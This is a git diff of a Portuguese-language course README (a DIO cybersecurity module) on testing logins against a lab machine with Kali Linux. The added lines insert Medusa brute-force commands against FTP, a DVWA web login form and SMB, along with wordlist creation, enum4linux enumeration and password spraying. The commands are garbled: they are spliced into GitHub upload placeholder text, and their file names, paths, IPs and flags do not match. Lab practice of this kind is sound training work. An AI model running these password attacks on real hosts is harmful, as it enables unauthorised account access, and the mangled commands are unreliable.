@@ -1,4 +1,4 @@
-[1 Kali Linux  Teste de conectividade.txt](https://github.com/user-attachments/files/35562103/1.Kali.Linux.Teste.de.conectividade.txt)# DIOcybersecurity
+[3 Kali Linux  Conexão ao serviço FTP.txt](https://github.com/user-attachments/files/35562200/3.Kali.Linux.Conexao.ao.servico.FTP.txt)[2 Kali Linux Medusa e autenticação FTP.txt](https://github.com/user-attachments/files/35562198/2.Kali.Linux.Medusa.e.autenticacao.FTP.txt)[1 Kali Linux  Criação das listas.txt](https://github.com/user-attachments/files/35562195/1.Kali.Linux.Criacao.das.listas.txt)[3 Kali Linux  Criação das listas SMB.txt](https://github.com/user-attachments/files/35562169/3.Kali.Linux.Criacao.das.listas.SMB.txt)[2 Kali Linux  Abri o serviço.txt](https://github.com/user-attachments/files/35562168/2.Kali.Linux.Abri.o.servico.txt)[1 Kali Linux  Conexão ao serviço.txt](https://github.com/user-attachments/files/35562167/1.Kali.Linux.Conexao.ao.servico.txt)[1 Kali Linux  Conexão ao serviço.txt](https://github.com/user-attachments/files/35562140/1.Kali.Linux.Conexao.ao.servico.txt)[2 Kali Linux Medusa descobri senha fromulario weg.txt](https://github.com/user-attachments/files/35562132/2.Kali.Linux.Medusa.descobri.senha.fromulario.weg.txt)[1 Kali Linux  Criação das listas.txt](https://github.com/user-attachments/files/35562129/1.Kali.Linux.Criacao.das.listas.txt)[1 Kali Linux  Teste de conectividade.txt](https://github.com/user-attachments/files/35562103/1.Kali.Linux.Teste.de.conectividade.txt)# DIOcybersecurity
 # DIO | Módulo 4 — Segurança de login no Kali Linux
 
 Aprenda a verificar a conexão com uma máquina de laboratório, identificar serviços e reconhecer tentativas de login aceitas e recusadas em FTP, DVWA e SMB.
@@ -41,17 +41,23 @@ Quando o programa pedir, digite o usuário e a senha da conta de teste fornecida
 
 Digite `quit` para fechar a sessão.
 
-Código: 1 Kali Linux  Conectividade e verificação de serviços
+Código 1: Kali Linux  Conectividade e verificação de serviços
 
 [Uploadping -c 3 192.168.56.102ing 1 Kali Linux  Teste de conectividade.txt…]()
-
 
 [Uploading 2 Kali Linux  Identinmap -sV -p 21,22,80,445,139 192.168.56.192ficação de serviços com Nmap.txt…]()
 
 [Uploading 3 Kali Linux  Coftp 192.168.56.192nexão ao serviço FTP.txt…]()
 
 
+Código 2 :  Kali Linux  Conectividade e descobrir senha de acesso
 
+[Uecho -e "user\nmsfadmin\nadmin\nroot" > users.txt
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txtploading 1 Kali Linux  Criação das listas.txt…]()
+
+[medusa -h 192.168.56.192 -u user.txt -p  pass.txt -m ftp -t 6Uploading 2 Kali Linux Medusa e autenticação FTP.txt…]()
+
+[Upftp 192.168.56.192loading 3 Kali Linux  Conexão ao serviço FTP.txt…]()
 
 
 ## 4. Testar o login web no DVWA
@@ -62,7 +68,16 @@ Código: 1 Kali Linux  Conectividade e verificação de serviços
 
 Se houver logs de autenticação, confira os dois horários. O código HTTP `200` pode aparecer mesmo quando o login é recusado.
 
-Código: 
+Código:  Kali Linux  Ataque de força bruta em formulários de login web
+
+[Uploaecho -e "user\nmsfadmin\nadmin\nroot" > users.txt
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+echo -e "user\nmsfadmin\nadmin\nroot" > users.txtding 1 Kali Linux  Criação das listas.txt…]()
+
+[Uploading medusa -h 192.168.56.192 -u user.txt -p  pass.txt -m http\
+-m PAGE:'/dwva/login.php' \
+-m FORM:'username=^USER^&password=^PASS^&Login=login' \
+-m 'FAIL=Login failed' -t 62 Kali Linux Medusa descobri senha fromulario weg.txt…]()
 
 
 ## 5. Conferir os compartilhamentos SMB
@@ -75,7 +90,24 @@ smbclient -L //192.168.56.102 -U USUARIO_DE_TESTE
 
 Digite a senha quando solicitada. Anote os nomes dos compartilhamentos listados e compare com os que a conta deveria visualizar.
 
-Código: 
+Código: Kali Linux  Ataque Enumeração SMB e Password Spraying
+
+[Uploading enum4linux -a 192.168.56.102 | tee enum4_output.txt 1 Kali Linux  Conexão ao serviço.txt…]()
+
+[Uploadin  less enum4_output_auth.txtg 2 Kali Linux  Abri o serviço.txt…]()
+
+[Upecho -e "user\nmsfadmin\nservice" > smb_users.txt
+loading 3 Kali Linux  Criação das listas SMB.txt…]()
+
+[4 Kali Linux  Criação das senhas SMB.txt](https://github.com/user-attachments/files/35562174/4.Kali.Linux.Criacao.das.senhas.SMB.txt)
+echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
+
+medusa -h 192.168.56.102 -U smb_user.txt -P  senhas_spray.txt -M smbnt -t 2 -T 50
+[5  Kali Linux Medusa.txt](https://github.com/user-attachments/files/35562177/5.Kali.Linux.Medusa.txt)
+
+smbclient -L //192.168.56.102 -U msfadmin
+[6  Kali Linux Comando SMBClient.txt](https://github.com/user-attachments/files/35562178/6.Kali.Linux.Comando.SMBClient.txt)
+
 
 
 ## O que a aula demonstra
